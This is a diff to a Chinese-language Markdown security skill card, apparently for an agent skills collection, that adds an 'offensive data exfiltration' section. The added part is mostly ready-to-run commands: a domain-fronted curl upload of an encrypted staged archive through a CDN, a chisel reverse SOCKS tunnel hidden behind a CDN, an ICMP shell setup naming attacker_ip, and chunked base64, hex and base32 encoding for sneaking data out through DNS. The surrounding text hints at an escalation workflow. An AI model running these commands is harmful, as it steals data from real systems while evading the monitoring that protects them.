@@ -128,6 +128,39 @@ wc -l < /srv/data/<TABLE>.tsv > /tmp/cnt.local
 diff <(sort /tmp/cnt.server) <(sort /tmp/cnt.local) && echo COUNT_MATCH      # 三数自洽才算完
 ```
 
+### 补充：offensive-data-exfiltration 的可执行细节
+
+> 源卡 `hermes-skills/security/offensive-data-exfiltration/SKILL.md`（19708 B）已并入本卡；以下是从该卡命令面提炼的可执行细节。
+
+**HTTPS Tunneling**
+
+```bash
+# Outer SNI = legitimate-site.azureedge.net; inner Host = your collection server
+curl -s -H "Host: your-collection.azureedge.net" \
+    --data-binary @/tmp/staged.tar.enc https://legitimate-site.azureedge.net/upload
+
+# chisel full tunnel behind CDN
+chisel server --port 443 --reverse --auth user:pass  # server side
+chisel client --header "Host: your-collection.azureedge.net" \
+    https://legitimate-cdn-domain.com R:socks         # client side
+```
+
+**ICMP Tunneling**
+
+```bash
+# Attacker
+sysctl -w net.ipv4.icmp_echo_ignore_all=1
+python3 icmpsh_m.py attacker_ip target_ip
+```
+
+**Encoding and Encryption**
+
+```bash
+base64 -w0 staged.tar.gz | fold -w 60 > /tmp/chunks.txt      # base64 chunks
+xxd -p staged.enc > staged.hex                                 # hex for DNS labels
+python3 -c "import base64; print(base64.b32encode(open('staged.enc','rb').read()).decode())"
+```
+
 ## 四、升级路径
 
 | 拿到什么 | 下一步 | 交给谁 |
